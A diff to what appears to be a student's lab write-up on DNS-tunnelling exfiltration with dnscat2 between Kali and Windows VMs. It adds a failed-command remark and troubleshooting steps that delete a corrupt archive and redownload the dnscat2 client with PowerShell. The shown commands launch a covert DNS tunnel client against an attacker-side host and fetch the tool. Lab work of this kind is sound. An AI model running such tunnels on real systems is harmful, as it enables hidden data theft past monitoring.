@@ -53,6 +53,12 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
 
 * **Windows VM**: Run dnscat2 on Windows: 
    * `dnscat2.exe --secret=<your_secret_key> 10.0.17.49`
+   * My command here did not work.
+
+### Troubleshooting🔨 
+* Windows dns2cat was corrupt so we are getting rid of it and redownloading a new version:
+   * Remove-Item C:\temp\dnscat2.zip
+   * Invoke-WebRequest -Uri "https://downloads.skullsecurity.org/dnscat2/dnscat2-v0.07-client-  win32.zip" -OutFile "C:\temp\dnscat2.zip"
 
 * **KALI VM**: View sessions and interact with session 1:
    * `sessions`
